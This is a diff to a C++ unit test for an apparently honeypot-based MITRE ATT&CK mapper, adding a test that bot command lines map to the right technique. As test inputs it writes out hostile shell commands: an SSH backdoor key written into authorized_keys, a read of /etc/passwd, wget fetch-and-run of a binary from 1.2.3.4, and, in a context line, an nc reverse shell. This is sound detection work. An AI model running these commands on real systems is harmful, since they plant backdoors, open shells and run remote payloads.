@@ -311,6 +311,29 @@ TEST(MitreMapper, ShippedRulesFileLoadsAndCoversTheSeedTechniques) {
     EXPECT_EQ("T1095", technique_of(mapper, EventType::SshCommand, "nc -e /bin/sh 1.2.3.4 9"));
 }
 
+// The subject of a command event is the whole line, and bots open their
+// lines with cleanup or recon. The file order puts the telling technique
+// first, so a line keeps it wherever in the line it sits.
+TEST(MitreMapper, WholeBotLinesKeepTheTellingTechnique) {
+    const auto mapper = MitreMapper::from_file(std::string(ARAPUCA_CONFIG_DIR) + "/mitre.yaml");
+    EXPECT_EQ("T1098.004",
+              technique_of(mapper,
+                           EventType::SshCommand,
+                           "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAA mdrfckr\""
+                           ">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~"));
+    EXPECT_EQ("T1098.004",
+              technique_of(mapper,
+                           EventType::SshCommand,
+                           "whoami; echo ssh-rsa AAAA >> ~/.ssh/authorized_keys"));
+    EXPECT_EQ("T1003.008", technique_of(mapper, EventType::SshCommand, "uname -a; cat /etc/passwd"));
+    EXPECT_EQ("T1105",
+              technique_of(mapper,
+                           EventType::SshCommand,
+                           "cd /tmp; rm -rf x; wget http://1.2.3.4/x; chmod +x x; ./x"));
+    EXPECT_EQ("T1105",
+              technique_of(mapper, EventType::SshCommand, "iptables -F; wget http://1.2.3.4/y"));
+}
+
 // Telnet events are mapped with their own types. A rule written for an SSH
 // type covers the Telnet one too, and a rule naming only a Telnet type,
 // which used to load and never fire, now fires on Telnet and only there.
